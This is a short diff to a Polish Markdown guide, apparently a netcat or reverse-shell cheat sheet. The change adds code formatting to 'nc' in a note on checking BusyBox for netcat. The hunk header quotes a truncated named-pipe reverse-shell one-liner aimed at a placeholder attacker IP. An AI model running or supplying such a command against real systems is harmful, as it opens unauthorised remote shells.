@@ -117,7 +117,7 @@ rm -f /tmp/bkpipe;mknod /tmp/bkpipe p;/bin/sh 0</tmp/bkpipe | nc <ATTACKER-IP> <
 
 ## BusyBox
 
-BusyBox łączy wiele narzędzi w jeden niewielki plik wykonywalny i jest często spotykany w małych lub wbudowanych systemach Linux. Jeśli nie ma niezależnego nc, sprawdź, czy BusyBox udostępnia tę funkcję:<sup>[[8]](#references)[[19]](#references)</sup>
+BusyBox łączy wiele narzędzi w jeden niewielki plik wykonywalny i jest często spotykany w małych lub wbudowanych systemach Linux. Jeśli nie ma niezależnego `nc`, sprawdź, czy BusyBox udostępnia tę funkcję:<sup>[[8]](#references)[[19]](#references)</sup>
 
 ```bash
 busybox --list-full | grep -E '(^|/)nc$'
